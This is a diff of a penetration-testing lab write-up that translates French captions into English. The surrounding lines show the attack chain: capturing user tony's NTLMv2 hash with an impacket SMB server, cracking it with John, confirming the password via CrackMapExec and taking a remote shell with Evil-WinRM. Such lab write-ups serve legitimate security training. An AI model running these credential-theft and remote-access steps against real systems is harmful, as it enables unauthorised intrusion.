@@ -116,11 +116,11 @@ Listening with **impacket** to capture NTLMv2:
 impacket-smbserver smbFolder $(pwd) -smb2support
 ```
 
-Capture du hash NTLMv2 de l'utilisateur `tony`.
+Capture the NTLMv2 hash for user `tony`.
 
 <figure><img src="../../../.gitbook/assets/image (2366).png" alt=""><figcaption></figcaption></figure>
 
-Craquage du hash NTLM avec **John** :
+Crack the NTLM hash with **John**:
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
@@ -148,7 +148,7 @@ crackmapexec winrm 10.10.11.106 -u 'tony' -p 'liltony'
 
 <figure><img src="../../../.gitbook/assets/image (2369).png" alt=""><figcaption></figcaption></figure>
 
-**Prise de contrôle avec Evil-WinRM** :
+**Take control with Evil-WinRM**:
 
 ```bash
 evil-winrm -i 10.10.11.106 -u 'tony' -p 'liltony'
